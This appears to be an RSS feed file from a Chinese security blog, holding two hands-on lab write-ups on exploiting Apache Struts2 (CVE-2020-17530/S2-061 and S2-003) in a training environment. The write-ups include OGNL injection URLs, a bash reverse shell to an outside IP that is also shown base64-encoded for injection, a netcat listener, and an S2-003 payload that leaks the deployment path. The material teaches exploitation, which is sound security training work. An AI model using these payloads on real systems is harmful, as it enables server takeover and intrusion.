@@ -1,0 +1,398 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>Struts2 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/struts2/</link>
+    <description>Recent content in Struts2 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Sat, 06 Jun 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/struts2/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>Web 应用框架（Struts2）漏洞利用</title>
+      <link>https://yuexuan521.github.io/zh/posts/web%E5%BA%94%E7%94%A8%E6%A1%86%E6%9E%B6struts2%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</link>
+      <pubDate>Sat, 06 Jun 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/web%E5%BA%94%E7%94%A8%E6%A1%86%E6%9E%B6struts2%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</guid>
+      <description>通过分析 Struts2 漏洞原理、构造 POC 并执行系统命令，掌握 Struts2 漏洞的利用方法。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过分析Struts2漏洞的原理，构造Struts2漏洞的POC，利用Struts2漏洞对目标网站进行系统命令执行，并使用nc工具进行反弹shell，了解掌握Struts2漏洞的原理并构造POC对此漏洞利用进行进一步的渗透。</p>
+<h2 id="知识点">【知识点】</h2><p>Struts2漏洞</p>
+<h2 id="实验原理">【实验原理】</h2><p>Struts2框架是一个用于开发Java EE网络应用程序的开放源代码网页应用程序架构。它利用并延伸了Java Servlet API，鼓励开发者采用MVC架构。Struts2以WebWork优秀的设计思想为核心，吸收了Struts框架的部分优点，提供了一个更加整洁的MVC设计模式实现的Web应用程序框架。</p>
+<p>Apache Struts于2020年12月08日披露 S2-061 Struts 远程代码执行漏洞(CVE-2020-17530)，在使用某些tag等情况下可能存在OGNL表达式注入漏洞，从而造成远程代码执行,可能照成控制服务器等危害。S2-061是对S2-059沙盒进行的绕过。</p>
+<p>Struts在定义action类时，拥有特定的名称。其中<code>.do</code>是struts 1默认的后缀，<code>.action</code>是struts 2默认的后缀。</p>
+<p>Struts2 会对某些标签属性(比如 <code>id</code>，其他属性有待寻找) 的属性值进行二次表达式解析，因此当这些标签属性中使用了<code>%{x}</code>且<code>x</code>的值用户可控时，用户再传入一个 <code>%{payload}</code> 即可造成OGNL表达式执行。</p>
+<p>通过参数构造来解析Ognl表达式，例如<code>%{‘gcowsec-’+(2000+20).toString}</code>预计会被解析为gcowsec-2020。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos7 1台；防火墙 1台；Kali Linux 1台；Windows 10 1台；Windows 2016 1台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：火狐浏览器，BurpSuite，Netcat</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-79bd0b9933a9.webp">
+    <img src="/images/security/sec-79bd0b9933a9.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+</a></p>
+<blockquote>
+<p>注：为展现拓扑完整性，拓扑中为实验的拓扑启动的是子任务实验（中灰色部分表示为未启动状态，蓝色部分表示为启动状态)。</p>
+</blockquote>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>分析Struts2漏洞</li>
+<li>构造Struts2漏洞POC</li>
+<li>Struts2漏洞利用使用Netcat监听反弹</li>
+</ol>
+<h2 id="实验预期">【实验预期】</h2><p>1.分析Struts2漏洞</p>
+<p>2.构造Struts2漏洞POC</p>
+<p>3.Struts2漏洞利用使用Netcat监听反弹</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1分析struts2漏洞">1.分析Struts2漏洞</h3><h4 id="1登录攻击机2-windows">（1）登录攻击机2-Windows</h4><p>登录实验拓扑图左下方的【攻击机2-Windows】，打开虚拟机桌面中的火狐浏览器，输入URL地址：<code>www.zd2.zhidaf.com:8080</code>并按回车键，访问目标网站，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-fc6b2e935554.webp">
+    <img src="/images/security/sec-fc6b2e935554.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）登录攻击机2-Windows 配图 2"
+         
+         loading="lazy" decoding="async" width="862" height="234"/>
+</a></p>
+<p>在火狐浏览器中，通过F12功能键查看网站源代码，发现源码链接中包含.action后缀，并且包含“Struts 2.0.1”字样的注释说明，因此可以判断当前站点使用Struts2框架进行搭建，并且id值为空，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3665ee459fab.webp">
+    <img src="/images/security/sec-3665ee459fab.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）登录攻击机2-Windows 配图 3"
+         
+         loading="lazy" decoding="async" width="1162" height="634"/>
+</a></p>
+<h4 id="2strunts2漏洞验证">（2）Strunts2漏洞验证</h4><p>在浏览器的地址栏中，输入<code>www.zd2.zhidaf.com:8080/?id=%25%7b+%27ceshi-%27+%2b+(100+%2b+50).toString()%7d</code>并按回车键，发现所构造的ognl表达式被成功解析，id值变为“ceshi-150”，所执行Ognl表达式为<code>%{'ceshi-'+(100+50).toString()}</code>，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">www.zd2.zhidaf.com:8080/?id=%25%7b+%27ceshi-%27+%2b+(100+%2b+50).toString()%7d
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-72d4dcfb5151.webp">
+    <img src="/images/security/sec-72d4dcfb5151.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）Strunts2漏洞验证 配图 4"
+         
+         loading="lazy" decoding="async" width="1321" height="349"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-311c6d14124d.webp">
+    <img src="/images/security/sec-311c6d14124d.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）Strunts2漏洞验证 配图 5"
+         
+         loading="lazy" decoding="async" width="1426" height="805"/>
+</a></p>
+<h3 id="2构造struts2漏洞poc">2.构造Struts2漏洞POC</h3><h4 id="1浏览器代理服务配置">（1）浏览器代理服务配置</h4><p>单击火狐浏览器右上角【三】图标，弹出菜单栏，单击选择【选项】，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
+    <img src="/images/security/sec-a48c18273a66.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）浏览器代理服务配置 配图 6"
+         
+         loading="lazy" decoding="async" width="462" height="1099"/>
+</a></p>
+<p>依次单击【常规】→网络设置的【设置】按钮，进入火狐浏览器代理窗口，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
+    <img src="/images/security/sec-214557d016d5.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）浏览器代理服务配置 配图 7"
+         
+         loading="lazy" decoding="async" width="1440" height="921"/>
+</a></p>
+<p>单击【手动配置代理】单选按钮，【HTTP代理】那一栏设置为<code>127.0.0.1</code>，【端口】为8080，并单击【确定】按钮，完成浏览器代理服务配置，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-28c3c829dfe7.webp">
+    <img src="/images/security/sec-28c3c829dfe7.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）浏览器代理服务配置 配图 8"
+         
+         loading="lazy" decoding="async" width="1325" height="934"/>
+</a></p>
+<h4 id="2burpsuite抓包">（2）BurpSuite抓包</h4><p>双击桌面上的【BurpSuiteCommunity.exe】图标，打开BurpSuite工具，弹出窗口依次单击【Leave】→【Next】→【Start Burp】，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9c9377f06cb4.webp">
+    <img src="/images/security/sec-9c9377f06cb4.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 9"
+         
+         loading="lazy" decoding="async" width="824" height="626"/>
+</a>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f657edcef315.webp">
+    <img src="/images/security/sec-f657edcef315.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 10"
+         
+         loading="lazy" decoding="async" width="1438" height="952"/>
+</a>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0a66ebd8c387.webp">
+    <img src="/images/security/sec-0a66ebd8c387.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 11"
+         
+         loading="lazy" decoding="async" width="1440" height="952"/>
+</a></p>
+<p>弹出BurpSuite工具窗口后，单击【Proxy】选项卡，并单击【Options】选项卡，查看BurpSuite工具代理配置是否与火狐浏览器代理服务配置一致，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3da6c0d36504.webp">
+    <img src="/images/security/sec-3da6c0d36504.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 12"
+         
+         loading="lazy" decoding="async" width="1440" height="489"/>
+</a></p>
+<p>单击【Intercept】选项卡，并单击【Intercept is off】按钮，直至【Interccept is off】按钮变【Interccept is on】按钮，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6582fa5dd746.webp">
+    <img src="/images/security/sec-6582fa5dd746.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 13"
+         
+         loading="lazy" decoding="async" width="1041" height="266"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-23e813144bcf.webp">
+    <img src="/images/security/sec-23e813144bcf.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 14"
+         
+         loading="lazy" decoding="async" width="1417" height="265"/>
+</a></p>
+<p>在浏览器的地址栏中，输入<code>www.zd2.zhidaf.com:8080</code>并按回车键，Burp Suite工具拦截到数据，右键空白处，弹出菜单后选择【Send to Reoeater】，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2a142551a622.webp">
+    <img src="/images/security/sec-2a142551a622.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 15"
+         
+         loading="lazy" decoding="async" width="1440" height="557"/>
+</a></p>
+<p>将数据包发送至Repeater模块后，右键单击选择【Change request method】选项，更改数据包请求方式，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8dc00ce23d23.webp">
+    <img src="/images/security/sec-8dc00ce23d23.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 16"
+         
+         loading="lazy" decoding="async" width="1089" height="703"/>
+</a></p>
+<p>更改数据包请求方式后，请求方式为POST，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9af0f80f6558.webp">
+    <img src="/images/security/sec-9af0f80f6558.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 17"
+         
+         loading="lazy" decoding="async" width="850" height="631"/>
+</a></p>
+<p>删除第10~11行代码，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-843dd06b7730.webp">
+    <img src="/images/security/sec-843dd06b7730.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 18"
+         
+         loading="lazy" decoding="async" width="841" height="493"/>
+</a></p>
+<p>双击桌面上的工具文件夹，找到payload.txt文件，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-61cfa17b4222.webp">
+    <img src="/images/security/sec-61cfa17b4222.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 19"
+         
+         loading="lazy" decoding="async" width="1440" height="525"/>
+</a></p>
+<p>打开payload.txt文件，复制里面的payload的内容至BurpSuite的请求数据中，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d37519fff68a.webp">
+    <img src="/images/security/sec-d37519fff68a.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 20"
+         
+         loading="lazy" decoding="async" width="844" height="982"/>
+</a></p>
+<p>单击左侧【Send】按钮，构造Payload，获取目标网站服务器的用户id，当前目标服务器用户为root，则表示可成功执行系统命令，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7cba9ccb1eb0.webp">
+    <img src="/images/security/sec-7cba9ccb1eb0.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 21"
+         
+         loading="lazy" decoding="async" width="1440" height="771"/>
+</a></p>
+<p>单击BurpSuite的【Decoder】选项卡，对所需Bash语句进行base64编码，左侧大空白区填写bash语句，输入以下bash语句，bash语句表示为使用TCP协议连接67.220.91.30的5555端口，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">bash –i &gt;&amp; /dev/tcp/ 67.220.91.30/5555 0&gt;&amp;1
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0a9da111f7a9.webp">
+    <img src="/images/security/sec-0a9da111f7a9.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 22"
+         
+         loading="lazy" decoding="async" width="1440" height="241"/>
+</a></p>
+<p>单击【Encode as …】拉下菜单，选择【Base64】，将其bash语句编码为base64，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3b93d4700fe9.webp">
+    <img src="/images/security/sec-3b93d4700fe9.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 23"
+         
+         loading="lazy" decoding="async" width="319" height="504"/>
+</a></p>
+<p>下方则显示bash语句编码后的base64，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-da41349a4f9f.webp">
+    <img src="/images/security/sec-da41349a4f9f.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 24"
+         
+         loading="lazy" decoding="async" width="1440" height="410"/>
+</a></p>
+<p>复制base64编码，单击【Repeater】选项卡，输入以下命令，替换payload的【id】字符串，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">bash -c {echo,YmFzaCAtaSA+JiAvZGV2L3RjcC82Ny4yMjAuOTEuMzAvNTU1NSAwPiYx}|{base64,-d}|{bash,-i}
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5c3322112ecb.webp">
+    <img src="/images/security/sec-5c3322112ecb.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）BurpSuite抓包 配图 25"
+         
+         loading="lazy" decoding="async" width="838" height="888"/>
+</a></p>
+<blockquote>
+<p>注：在构造的新数据包中其中add()函数内需要指定base64编码后的bash语句，bash –c指令会从第一个非选项参数后面的字符串中读取命令，如果字符串有多个空格，第一个空格前面的字符串是要执行的命令。通过管道符“|”进行命令拼接，再次将编码后的Bash语句进行base64解码，然后在系统中执行。</p>
+</blockquote>
+<h3 id="3struts2漏洞利用使用netcat监听反弹">3.Struts2漏洞利用使用Netcat监听反弹</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入账号密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6a305887d6d9.webp">
+    <img src="/images/security/sec-6a305887d6d9.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（1）登录攻击机1-kali Linux 配图 26"
+         
+         loading="lazy" decoding="async" width="1440" height="932"/>
+</a></p>
+<h4 id="2开启netcat监听">（2）开启Netcat监听</h4><p>登录实验拓扑图左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+    <img src="/images/security/sec-6beac2af503f.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）开启Netcat监听 配图 27"
+         
+         loading="lazy" decoding="async" width="326" height="584"/>
+</a></p>
+<p>在终端窗口中输入以下命令，使用netcat开启本地监听，本地监听端口为5555，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">nc -lvvp 5555
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f4449621eb8a.webp">
+    <img src="/images/security/sec-f4449621eb8a.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）开启Netcat监听 配图 28"
+         
+         loading="lazy" decoding="async" width="841" height="141"/>
+</a></p>
+<blockquote>
+<p>注：以下为-lvvp命令的详解：</p>
+<ul>
+<li>-l 监听模式</li>
+<li>-vv 比-v更详细的输出</li>
+<li>-p 设置本地端口</li>
+<li>-e 绑定命令行</li>
+</ul>
+</blockquote>
+<p>返回至【攻击机2-Windows】虚拟机中，在Burpsuite抓包工具的Repeater模块中，单击【Send】按钮，右侧响应报文回显结果为空，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-8af041ecd33d.webp">
+    <img src="/images/security/sec-8af041ecd33d.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（2）开启Netcat监听 配图 29"
+         
+         loading="lazy" decoding="async" width="1411" height="994"/>
+</a></p>
+<h4 id="3shell反弹">（3）shell反弹</h4><p>当包含bash语句的恶意请求数据包被发送，此时bash指令被写入和执行，【攻击机1-kali Linux】中所创建的nc监听即可被响应，可以发现响应结果中包含目标服务器的终端标识符，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e07ed273f377.webp">
+    <img src="/images/security/sec-e07ed273f377.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（3）shell反弹 配图 30"
+         
+         loading="lazy" decoding="async" width="1111" height="291"/>
+</a></p>
+<p>执行<code>ip add</code>命令，可以发现当前目标服务器的IP地址为172.18.0.2/16，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-10461d5c0c22.webp">
+    <img src="/images/security/sec-10461d5c0c22.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（3）shell反弹 配图 31"
+         
+         loading="lazy" decoding="async" width="1066" height="487"/>
+</a></p>
+<p>执行ls命令可以发现，存在Dockerfile文件，并且终端提示符中看似是一个docker容器名称，由此基本可以断定当前网站服务是部署在目标服务器的Docker容器中，如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f9498b5ecfeb.webp">
+    <img src="/images/security/sec-f9498b5ecfeb.webp"
+         alt="Web 应用框架（Struts2）漏洞利用：（3）shell反弹 配图 32"
+         
+         loading="lazy" decoding="async" width="469" height="202"/>
+</a></p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，分析Struts2漏洞的原理，构造Struts2漏洞的POC，利用Struts2漏洞对目标网站进行系统命令执行，并使用nc工具进行反弹shell，了解掌握Struts2漏洞的原理并构造POC对此漏洞利用进行进一步的渗透，满足实验预期要求。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Struts2 框架漏洞</title>
+      <link>https://yuexuan521.github.io/zh/posts/struts2%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/</link>
+      <pubDate>Tue, 03 Feb 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/struts2%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/</guid>
+      <description>使用POC分别对Struts-S2-003进行利用，获取站点框架部署信息。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>使用POC分别对Struts-S2-003进行利用，获取站点框架部署信息。</p>
+<h2 id="知识点">【知识点】</h2><p>Struts2、POC。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Struts2是一个基于MVC设计模式的web应用框架，它本质上相当于一个servlet，在MVC设计模式中，Struts2作为控制器来建立模型与视图的数据交互，相对于其它框架来说，Struts框架是漏洞之王。
+Struts-S2-003该漏洞允许恶意用户绕过ParametersInterceptor内置的“#”使用保护，从而能够操纵服务器端上下文对象。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端： Windows2008主机* 2台</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-eab1c862b9d7.webp">
+    <img src="/images/security/sec-eab1c862b9d7.webp"
+         alt="Struts2 框架漏洞：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="661" height="287"/>
+</a></p>
+<h2 id="实验思路">【实验思路】</h2><p>Struts-S2-003利用。</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-struts-s2-003利用">1. Struts-S2-003利用</h3><h4 id="1-登录拓扑图右侧的目标主机账号密码administratorcom1234双击桌面右下角tomcat图标单击start按钮再单击确定按钮开启tomcat服务如图所示">（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234，双击桌面右下角Tomcat图标，单击Start按钮，再单击【确定】按钮，开启Tomcat服务。如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a781131243c5.webp">
+    <img src="/images/security/sec-a781131243c5.webp"
+         alt="Struts2 框架漏洞：（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234…"
+         
+         loading="lazy" decoding="async" width="616" height="583"/>
+</a></p>
+<h4 id="2-登录拓扑图左侧的攻击端主机账号密码administraotrcom1234双击桌面左侧friefox图标打开火狐浏览器访问http1921681108080struts2-showcase-201showcaseaction如图所示">（2） 登录拓扑图左侧的攻击端主机，账号/密码：administraotr/com.1234,双击桌面左侧Friefox图标，打开火狐浏览器，访问http://192.168.1.10:8080/struts2-showcase-2.0.1/showcase.action，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-246dac7a9080.webp">
+    <img src="/images/security/sec-246dac7a9080.webp"
+         alt="Struts2 框架漏洞：（2） 登录拓扑图左侧的攻击端主机，账号/密码：administraotr/com.1234…"
+         
+         loading="lazy" decoding="async" width="1440" height="991"/>
+</a></p>
+<h4 id="3-利用构造好的poc执行ipconfig命令查看靶机ip等信息将以下poc复制到浏览器中进行访问或者直接将桌面poctxt文件中的poc1showcaseaction的内容复制如图所示">（3） 利用构造好的POC执行ipconfig命令，查看靶机IP等信息。将以下POC复制到浏览器中进行访问。或者直接将桌面poc.txt文件中的POC1(showcase.action)的内容复制，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9c443b86e313.webp">
+    <img src="/images/security/sec-9c443b86e313.webp"
+         alt="Struts2 框架漏洞：（3） 利用构造好的POC执行ipconfig命令，查看靶机IP等信息。将以下POC复制到浏…"
+         
+         loading="lazy" decoding="async" width="1440" height="220"/>
+</a></p>
+<h4 id="3-在浏览器地址栏中粘贴poc执行该poc后弹出正在打开showcaseaction对话框选中保存文件s前的单选按钮再单击对话框的确定按钮保存至本地如图所示">（3） 在浏览器地址栏中粘贴POC，执行该POC后，弹出【正在打开showcase.action】对话框，选中【保存文件(S)】前的单选按钮，再单击对话框的【确定】按钮，保存至本地，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0b6aeacd115b.webp">
+    <img src="/images/security/sec-0b6aeacd115b.webp"
+         alt="Struts2 框架漏洞：（3） 在浏览器地址栏中粘贴POC，执行该POC后，弹出【正在打开showcase.acti…"
+         
+         loading="lazy" decoding="async" width="912" height="721"/>
+</a></p>
+<h4 id="4-打开下载文件夹如图所示右击showcaseaction文件选中打开方式hedit-with-notepad使用notepad打开文件如图所示">（4） 打开【下载】文件夹，如图所示。右击showcase.action文件，选中【打开方式(H)】→Edit with Notepad++，使用Notepad++打开文件，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-db5798f3af6f.webp">
+    <img src="/images/security/sec-db5798f3af6f.webp"
+         alt="Struts2 框架漏洞：（4） 打开【下载】文件夹，如图所示。右击showcase.action文件，选中【打开方式…"
+         
+         loading="lazy" decoding="async" width="1215" height="336"/>
+</a>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5bd49c2aa033.webp">
+    <img src="/images/security/sec-5bd49c2aa033.webp"
+         alt="Struts2 框架漏洞：（4） 打开【下载】文件夹，如图所示。右击showcase.action文件，选中【打开方式…"
+         
+         loading="lazy" decoding="async" width="844" height="640"/>
+</a></p>
+<h4 id="5-如图所示文件内容包含目标主机的ip等信息">（5） 如图所示，文件内容包含目标主机的IP等信息。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c1e7f90480c1.webp">
+    <img src="/images/security/sec-c1e7f90480c1.webp"
+         alt="Struts2 框架漏洞：（5） 如图所示，文件内容包含目标主机的IP等信息。 配图 8"
+         
+         loading="lazy" decoding="async" width="874" height="370"/>
+</a></p>
+<h4 id="6-或者执行另一种poc获取部署路径poc如下">（6） 或者执行另一种POC，获取部署路径，POC如下：</h4><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">http://192.168.1.10:8080/struts2-showcase-2.0.1/showcase.action?(b)((&#39;%5C43context[%5C&#39;xwork.MethodAccessor.denyMethodExecution%5C&#39;]%5C75false&#39;)(b))&amp;(g)((&#39;%5C43req%5C75@org.apache.struts2.ServletActionContext@getRequest()&#39;)(d))&amp;(i2)((&#39;%5C43xman%5C75@org.apache.struts2.ServletActionContext@getResponse()&#39;)(d))&amp;(i95)((&#39;%5C43xman.getWriter().println(%5C43req.getRealPath(%22\%22))&#39;)(d))&amp;(i99)((&#39;%5C43xman.getWriter().close()&#39;)(d))
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h4 id="7-也可以直接将桌面poctxt中poc2的内容复制到浏览器中执行如图所示">（7） 也可以直接将桌面poc.txt中POC2的内容复制到浏览器中执行，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a00fa0304260.webp">
+    <img src="/images/security/sec-a00fa0304260.webp"
+         alt="Struts2 框架漏洞：（7） 也可以直接将桌面poc.txt中POC2的内容复制到浏览器中执行，如图所示。 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="231"/>
+</a></p>
+<h4 id="8-浏览器返回结果如图所示返回部署路径">（8） 浏览器返回结果如图所示，返回部署路径。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e682f570d35c.webp">
+    <img src="/images/security/sec-e682f570d35c.webp"
+         alt="Struts2 框架漏洞：（8） 浏览器返回结果如图所示，返回部署路径。 配图 10"
+         
+         loading="lazy" decoding="async" width="1440" height="165"/>
+</a></p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
